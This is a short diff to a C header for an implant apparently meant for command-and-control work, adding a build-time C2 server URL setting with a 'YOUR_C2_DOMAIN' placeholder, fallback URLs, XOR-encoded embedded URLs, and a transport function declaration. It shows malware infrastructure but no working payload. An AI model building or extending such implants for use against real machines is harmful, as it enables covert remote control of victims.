@@ -93,8 +93,25 @@ typedef struct _C2_RESULT {
 } C2_RESULT, *PC2_RESULT;
 
 // =============================================
+// Build-time C2 URL configuration
+//   C2_URL / C2_FALLBACK_URLS (Makefile) override these via -D.
+//   When built with C2_URL, gen_profile.py embeds an XOR-encoded URL
+//   list and TransportSetServerURL() uses that instead.
+// =============================================
+#ifndef C2_SERVER_URL
+#define C2_SERVER_URL   "https://YOUR_C2_DOMAIN"
+#endif
+#ifndef C2_FALLBACK_URLS
+#define C2_FALLBACK_URLS ""
+#endif
+
+// =============================================
 // Transport functions
 // =============================================
+
+// Populate pConfig->szServerURL (decrypts embedded profile URL if present,
+// otherwise uses C2_SERVER_URL + C2_FALLBACK_URLS).
+VOID TransportSetServerURL(PIMPLANT_CONFIG pConfig);
 
 // Initialize WinHTTP handles + load server public key
 BOOL TransportInit(PIMPLANT_CONFIG pConfig);
